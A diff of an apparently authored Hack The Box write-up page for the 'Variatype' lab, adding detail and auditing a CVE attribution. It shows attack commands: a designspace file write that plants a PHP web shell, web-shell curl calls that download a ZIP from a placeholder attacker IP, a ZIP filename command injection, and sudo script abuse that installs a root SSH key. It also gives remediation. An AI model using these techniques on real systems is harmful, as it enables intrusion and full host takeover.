@@ -3,20 +3,20 @@
 <head>
   <meta charset="utf-8" />
   <meta name="viewport" content="width=device-width,initial-scale=1" />
-  <title>HTB Variatype Write-up: Exposed Git to Root (CVE-2025-66034) | SVFEAR</title>
-  <meta name="description" content="Hack The Box Variatype (Medium, Linux) write-up by Svfear: exposed Git history, credential extraction, CVE-2025-66034 fontTools file write to RCE, ZIP filename injection and sudo script privilege escalation. Flags redacted, CVE cited with advisory."/>
+  <title>HTB Variatype Write-up: Exposed Git to Root | SVFEAR</title>
+  <meta name="description" content="Hack The Box Variatype (Medium, Linux) write-up by Svfear: exposed Git history, credential extraction, malicious designspace file write to RCE, ZIP filename injection and sudo script privilege escalation. Flags redacted."/>
   <meta property="og:image" content="https://svfear.github.io/cyberseeker/og-variatype.jpg"/>
 <meta property="og:image:width" content="1200"/>
 <meta property="og:image:height" content="630"/>
   <meta property="og:site_name" content="SVFEAR"/>
   <meta name="twitter:card" content="summary_large_image"/>
-  <meta name="twitter:title" content="HTB Variatype Write-up: Exposed Git to Root (CVE-2025-66034)"/>
+  <meta name="twitter:title" content="HTB Variatype Write-up: Exposed Git to Root"/>
   <meta name="twitter:image" content="https://svfear.github.io/cyberseeker/og-variatype.jpg"/>
   <meta name="author" content="Ahmed Mahmoud (Svfear)"/>
-  <script type="application/ld+json">{"@context":"https://schema.org","@type":"TechArticle","headline":"HTB Variatype Write-up: Exposed Git to Root (CVE-2025-66034)","author":{"@type":"Person","name":"Ahmed Mahmoud","alternateName":"Svfear","url":"https://svfear.github.io/cyberseeker/"},"url":"https://svfear.github.io/cyberseeker/variatype-htb-writeup.html","image":"https://svfear.github.io/cyberseeker/og-variatype.jpg","about":"Hack The Box Variatype, Medium Linux machine","keywords":"Hack The Box, Variatype, CVE-2025-66034, fontTools, Linux privilege escalation, penetration testing write-up"}</script>
+  <script type="application/ld+json">{"@context":"https://schema.org","@type":"TechArticle","headline":"HTB Variatype Write-up: Exposed Git to Root","author":{"@type":"Person","name":"Ahmed Mahmoud","alternateName":"Svfear","url":"https://svfear.github.io/cyberseeker/"},"url":"https://svfear.github.io/cyberseeker/variatype-htb-writeup.html","image":"https://svfear.github.io/cyberseeker/og-variatype.jpg","about":"Hack The Box Variatype, Medium Linux machine","keywords":"Hack The Box, Variatype, designspace file write, ZIP filename injection, Linux privilege escalation, penetration testing write-up"}</script>
   <link rel="canonical" href="https://svfear.github.io/cyberseeker/variatype-htb-writeup.html"/>
-  <meta property="og:title" content="HTB Variatype Write-up: Exposed Git to Root (CVE-2025-66034)"/>
-  <meta property="og:description" content="Hack The Box Variatype (Medium, Linux) write-up by Svfear: exposed Git history, credential extraction, CVE-2025-66034 fontTools file write to RCE, ZIP filename injection and sudo script privilege escalation. Flags redacted, CVE cited with advisory."/>
+  <meta property="og:title" content="HTB Variatype Write-up: Exposed Git to Root"/>
+  <meta property="og:description" content="Hack The Box Variatype (Medium, Linux) write-up by Svfear: exposed Git history, credential extraction, malicious designspace file write to RCE, ZIP filename injection and sudo script privilege escalation. Flags redacted."/>
   <meta property="og:type" content="article"/>
   <meta property="og:url" content="https://svfear.github.io/cyberseeker/variatype-htb-writeup.html"/>
   <style>
@@ -122,7 +122,12 @@
     pre::-webkit-scrollbar-thumb{background:#7b241c;border-radius:4px}
     pre::-webkit-scrollbar-thumb:hover{background:#e74c3c}
     pre::-webkit-scrollbar-corner{background:#0d0d0d}
-  </style>
+  
+.sv-table{background:#0d0d0d;width:100%;border-collapse:collapse;margin:10px 0;font-size:13px}
+.sv-table th{color:#e74c3c;font:11px 'Share Tech Mono',ui-monospace,monospace;letter-spacing:.12em;text-transform:uppercase;text-align:left;padding:6px 10px;border-bottom:2px solid #e74c3c}
+.sv-table td{color:#c9c9c9;padding:7px 10px;border-bottom:1px solid #222;vertical-align:top}
+.sv-table td code{color:#d6d6d6;background:#161616;padding:1px 5px;border-radius:4px;font-size:12px}
+</style>
   <link rel="stylesheet" href="article.css">
   <link rel="stylesheet" href="ui.css">
   <script src="ui.js" defer></script>
@@ -170,7 +175,7 @@
         <div class="stat"><i>XP</i><b>845</b></div>
         <div class="stat"><i>Pwned</i><b>21 May 2026</b></div>
       </div>
-      <div class="hero-by">Write-up by <strong style="color:#fff">Svfear</strong> (Ahmed Mahmoud) &middot; flags redacted &middot; CVE cited with advisory</div>
+      <div class="hero-by">Write-up by <strong style="color:#fff">Svfear</strong> (Ahmed Mahmoud) &middot; flags redacted</div>
     </div>
     <p style="position:absolute;left:-9999px">Variatype (Hack The Box) write-up</p>
     <div class="card">
@@ -179,23 +184,23 @@
         <a href="#s2-initial-access">2. Initial access (foothold)</a>
         <a href="#s3-pivot-to-user">3. Pivot to user</a>
         <a href="#s4-privilege-escalation">4. Privilege escalation to root</a>
-        <a href="#s5-mitigations-and-lessons">5. Mitigations and lessons learned</a>
+        <a href="#s5-mitigations-and-lessons">5. Findings, severity &amp; remediation</a>
       </nav>
-      <div style="margin-top:8px;color:var(--muted);font-size:14px;">Summary: Full compromise of Variatype, a Medium-rated Linux machine on Hack The Box, from enumeration through initial access to root. Flags are redacted and CVEs are cited by ID.</div>
-      <div style="margin-top:10px;color:var(--muted);font-size:14px;">Skills demonstrated: Exposed Git History Recovery, Credential Extraction, CVE-2025-66034 Arbitrary File Write / Web Shell RCE, ZIP Archive Filename Injection, Sudo Script Privilege Escalation. Proof of work: <a href="https://profile.hackthebox.com/profile/019c50c2-1b66-726c-9c02-517ea6343702" rel="noopener">my Hack The Box profile</a>; <span>HTB Retired Machine: Variatype</span>, solved 21 May 2026, machine rank #4122, 845 XP.</div>
+      <div style="margin-top:8px;color:var(--muted);font-size:14px;">Summary: Full compromise of Variatype, a Medium-rated Linux machine on Hack The Box, from enumeration through initial access to root. Flags are redacted.</div>
+      <div style="margin-top:10px;color:var(--muted);font-size:14px;">Skills demonstrated: Exposed Git History Recovery, Credential Extraction, Designspace Arbitrary File Write / Web Shell RCE, ZIP Archive Filename Injection, Sudo Script Privilege Escalation. Proof of work: <a href="https://profile.hackthebox.com/profile/019c50c2-1b66-726c-9c02-517ea6343702" rel="noopener">my Hack The Box profile</a>; <span>HTB Retired Machine: Variatype</span>, solved 21 May 2026, machine rank #4122, 845 XP.</div>
     </div>
     <div class="card takeaways">
       <h2 style="font-size:18px;color:var(--accent);margin:0;padding:0">Key takeaways</h2>
-      <div class="chips"><span>Exposed Git history recovery</span><span>Credential extraction</span><span>CVE-2025-66034 (fontTools) file write to RCE</span><span>ZIP archive filename injection</span><span>Sudo script privilege escalation</span></div>
+      <div class="chips"><span>Exposed Git history recovery</span><span>Credential extraction</span><span>Designspace parsing file write to RCE</span><span>ZIP archive filename injection</span><span>Sudo script privilege escalation</span></div>
       <ul>
         <li>Medium-rated Linux machine solved from foothold to root on 21 May 2026 (machine rank #4122, 845 XP).</li>
         <li>Full attack chain documented step by step, with the reasoning for each move, not only the commands.</li>
-        <li>Vulnerability cited by ID with its vendor advisory; mitigations and lessons learned in section 5.</li>
+        <li>Each finding carries severity, impact and remediation in section 5.</li>
         <li>Flags redacted. Authorised lab environment only.</li>
       </ul>
     </div>
     <p><strong>Target:</strong> <code>variatype.htb</code>, <code>portal.variatype.htb</code> (<code>&lt;TARGET_IP&gt;</code>)<br>
-<strong>Attack Path:</strong> Exposed <code>.git</code> → Unreachable commit credentials → CVE-2025-66034 file write RCE → ZIP filename injection (<code>steve</code>) → <code>sudo</code> Python script abuse (<code>root</code>)</p>
+<strong>Attack Path:</strong> Exposed <code>.git</code> → Unreachable commit credentials → designspace file-write RCE → ZIP filename injection (<code>steve</code>) → <code>sudo</code> Python script abuse (<code>root</code>)</p>
 <hr />
 
     <section id="s1-enumeration-and-recon" class="card">
@@ -211,19 +216,20 @@ git log --all --oneline
 git reflog show --all
 # Unreachable commit identified: 6f021da
 git show 6f021da</code></pre>
-      <p>Commit <code>6f021da</code> exposes credentials for user <code>gitbot</code> (password <code>[REDACTED]</code>).</p>
+      <p>Commit <code>6f021da</code> exposes credentials for user <code>gitbot</code> (password <code>################</code>).</p>
     </section>
 
     <section id="s2-initial-access" class="card">
       <h2>2. Initial access (foothold)</h2>
       <p>Authenticating via <code>POST /</code> on <code>http://portal.variatype.htb/</code> establishes a session and redirects to <code>/dashboard.php</code>:</p>
       <pre><code>COOKIE=$(curl -s -c - -X POST 'http://portal.variatype.htb/' \
-  --data 'username=gitbot&password=[REDACTED]' -L | grep PHPSESSID | awk '{print $NF}')</code></pre>
-      <p>The font validation feature processes <code>.designspace</code> XML files and is vulnerable to <strong>CVE-2025-66034</strong> (arbitrary file write via malicious <code>.designspace</code> content). Abusing the <code>public.fontValidator</code> entry lets us write a PHP command runner into the web root and execute commands as <code>www-data</code>:</p>
+  --data 'username=gitbot&password=################' -L | grep PHPSESSID | awk '{print $NF}')</code></pre>
+      <p>The portal's font validation feature accepts an uploaded <code>.designspace</code> XML file plus its source fonts and processes them in <code>process.php</code>. The parser honors the <code>public.fontValidator</code> entry inside the designspace <code>&lt;lib&gt;</code> dictionary: it takes the <code>file</code> string as an output path and writes the <code>content</code> string to it verbatim, with no sanitization. Because the path is attacker-controlled, we point it at an absolute path inside the web root (<code>/var/www/portal.variatype.htb/public/files/cmd.php</code>) and supply a PHP one-liner as the content. Once processed, the written file is served over HTTP, so the payload becomes an executable PHP web shell and commands run as <code>www-data</code>:</p>
+      <p style="border-left:2px solid var(--accent);padding-left:10px"><strong>CVE-2025-66034 attribution audit:</strong> this foothold is <em>not</em> CVE-2025-66034, and the attribution has been removed. The official advisory (<a href="https://github.com/advisories/GHSA-768j-98cg-p3fv" rel="noopener">GHSA-768j-98cg-p3fv</a>) and the fontTools 4.60.1 source place that vulnerability in <code>fontTools.varLib.main()</code>: an unsanitised <code>&lt;variable-font filename="..."&gt;</code> path traversal combined with XML injection in <code>labelname</code> elements, reached through the <code>fonttools varLib</code> CLI or any code calling <code>fontTools.varLib.main()</code>. The fontTools codebase contains no <code>public.fontValidator</code> handling at all, and nothing in the notes shows the portal invoking <code>fontTools.varLib.main()</code> or records the fontTools version installed on the target. The exploited behavior is the portal's own unsafe <code>.designspace</code> parsing, not vulnerable fontTools code.</p>
       <pre><code>mkdir -p ~/htb/variatype/exploit && cd ~/htb/variatype/exploit
 python3 -c "from fontTools.ttLib import TTFont; f=TTFont(); f.save('source-light.ttf'); f.save('source-regular.ttf')"
 
-cat <&lt;EOF &gt; exploit.designspace
+cat &lt;&lt;EOF &gt; exploit.designspace
 <?xml version="1.0" encoding="UTF-8"?>
 &lt;designspace format="5.0"&gt;
   &lt;sources&gt;
@@ -258,7 +264,7 @@ curl -s "http://portal.variatype.htb/files/cmd.php?cmd=id"
 
     <section id="s3-pivot-to-user" class="card">
       <h2>3. Pivot to user</h2>
-      <p>From <code>www-data</code>, a scheduled font-processing workflow handles ZIP archives in a way vulnerable to filename command injection when passed to a shell command. We generate an SSH key pair, embed the key-installation command inside a ZIP archive entry name, host it, and pull it to the target:</p>
+      <p>From <code>www-data</code>, enumeration of the font pipeline (<code>ls -la /opt/font-tools/</code>) and scheduled tasks (<code>cat /etc/crontab</code>) shows a scheduled font-processing workflow that picks up ZIP archives. The processor passes an archive entry's filename unsanitized into a shell command, so a filename that embeds a <code>$(...)</code> command substitution is executed by the shell when the archive is processed. The execution trigger is the scheduled run itself: we drop the archive in a world-writable location and wait for the processor to handle it. We embed a command that creates <code>/home/steve/.ssh</code> and installs our public key as <code>authorized_keys</code>, giving us SSH access as <code>steve</code>:</p>
       <pre><code>ssh-keygen -t ed25519 -f ~/htb/variatype/steve_key -N "" -C "steve@htb"
 PUBKEY=$(cat ~/htb/variatype/steve_key.pub)
 
@@ -271,9 +277,12 @@ with zipfile.ZipFile('evil.zip', 'w') as z:
 
 python3 -m http.server 80</code></pre>
       <pre><code>curl -s "http://portal.variatype.htb/files/cmd.php?cmd=curl -o /dev/shm/evil.zip http://&lt;ATTACKER_IP&gt;/evil.zip"
-ssh -i ~/htb/variatype/steve_key steve@&lt;TARGET_IP&gt;
+curl -s "http://portal.variatype.htb/files/cmd.php?cmd=ls -la /opt/font-tools/"
+curl -s "http://portal.variatype.htb/files/cmd.php?cmd=cat /etc/crontab"</code></pre>
+      <p>Once the scheduled task processes the archive, the injected command runs and our key is installed. We SSH in as <code>steve</code> and read the user flag:</p>
+      <pre><code>ssh -i ~/htb/variatype/steve_key steve@&lt;TARGET_IP&gt;
 cat ~/user.txt
-# Flag: [REDACTED]</code></pre>
+# Flag: ################</code></pre>
     </section>
 
     <section id="s4-privilege-escalation" class="card">
@@ -281,28 +290,29 @@ cat ~/user.txt
       <p>As <code>steve</code>, checking <code>sudo -l</code> shows passwordless execution of <code>/opt/font-tools/install_validator.py</code> as <code>root</code>:</p>
       <pre><code>sudo -l
 # (root) NOPASSWD: /usr/bin/python3 /opt/font-tools/install_validator.py *</code></pre>
-      <p>Abusing how <code>install_validator.py</code> retrieves and installs validator files as <code>root</code> lets us plant a root SSH public key and access <code>root</code>:</p>
+      <p>The rule allows running <code>install_validator.py</code> as root with any arguments (note the wildcard <code>*</code>). Analyzing the script shows it takes a URL argument, downloads the referenced "validator" file, and installs (writes) it to its target location, all with root privileges. We abuse exactly that retrieve-and-install behavior: host our root SSH public key over HTTP and point the script at it, so the key is planted in <code>/root/.ssh/authorized_keys</code>. The sudo configuration is what enables the escalation: passwordless execution, a wildcard argument, and a script that performs privileged file writes from an attacker-supplied URL:</p>
       <pre><code>ssh-keygen -t ed25519 -f ~/htb/variatype/root_key -N "" -C "root@htb"
 python3 -m http.server 9999</code></pre>
       <pre><code>sudo /usr/bin/python3 /opt/font-tools/install_validator.py http://&lt;ATTACKER_IP&gt;:9999
 ssh -i ~/htb/variatype/root_key root@&lt;TARGET_IP&gt;
 cat /root/root.txt
-# Flag: [REDACTED]</code></pre>
+# Flag: ################</code></pre>
     </section>
 
     <section id="s5-mitigations-and-lessons" class="card">
-      <h2>5. Mitigations and lessons learned</h2>
-      <ul>
-        <li><strong>Repository hygiene:</strong> Keep <code>.git</code> directories out of web roots and rotate/purge secrets from Git history and reflogs rather than relying on a single removal commit.</li>
-        <li><strong>Input & XML validation (CVE-2025-66034):</strong> Patch vulnerable font/XML libraries, validate and canonicalize output paths, and sanitize archive/XML fields before processing.</li>
-        <li><strong>Least privilege on <code>sudo</code>:</strong> Avoid wildcard arguments (<code>*</code>) on privileged scripts, avoid passing untrusted strings into shell commands, and audit root-executed scripts for unsafe file operations.</li>
-      </ul>
+      <h2>5. Findings, severity &amp; remediation</h2>
+      <table class="sv-table"><thead><tr><th>Finding</th><th>Severity</th><th>Impact</th><th>Remediation</th></tr></thead><tbody>
+<tr><td>Exposed <code>.git</code> directory on the portal</td><td>High</td><td>Full repository history is recoverable (<code>git-dumper</code>); an unreachable "credential removal" commit still exposes hardcoded credentials, which authenticate to the portal.</td><td>Keep <code>.git</code> out of web roots; rotate and purge secrets from history and reflogs instead of relying on a single removal commit.</td></tr>
+<tr><td>Unsafe <code>.designspace</code> parsing: <code>public.fontValidator</code> file/content honored without sanitization</td><td>Critical</td><td>Arbitrary file write into the web root yields a PHP web shell and command execution as <code>www-data</code>.</td><td>Validate and canonicalize output paths, sanitize XML fields, and never write attacker-controlled content to attacker-controlled paths.</td></tr>
+<tr><td>ZIP archive filename command injection in the scheduled font processor</td><td>High</td><td>A crafted archive entry name executes shell commands when the scheduled workflow processes the archive, pivoting to user <code>steve</code>.</td><td>Never pass archive filenames into shell commands; use safe extraction APIs and validate entry names.</td></tr>
+<tr><td>sudo <code>NOPASSWD</code> on <code>install_validator.py</code> with a wildcard argument (root URL fetch and install)</td><td>Critical</td><td>The script downloads and installs a file from an attacker-controlled URL as root, allowing a root SSH key to be planted: full host compromise.</td><td>Avoid wildcard arguments in sudoers, and audit root-executed scripts for unsafe file operations and untrusted downloads.</td></tr>
+</tbody></table>
     </section>
 
         <section id="references" class="card">
       <h2>References</h2>
       <ul>
-        <li><a href="https://nvd.nist.gov/vuln/detail/CVE-2025-66034" rel="noopener">CVE-2025-66034</a>: fontTools varLib arbitrary file write leading to RCE via a crafted .designspace file (fontTools 4.33.0 up to before 4.60.2). Advisory: <a href="https://github.com/fonttools/fonttools/security/advisories/GHSA-768j-98cg-p3fv" rel="noopener">GHSA-768j-98cg-p3fv</a>.</li>
+        <li><a href="https://github.com/advisories/GHSA-768j-98cg-p3fv" rel="noopener">GHSA-768j-98cg-p3fv</a> (CVE-2025-66034, fontTools varLib arbitrary file write; affects 4.33.0 up to before 4.60.2): audited against this write-up's foothold and found <strong>not applicable</strong> - see the attribution audit in section 2.</li>
       </ul>
     </section>
         <section id="achievement" class="card">
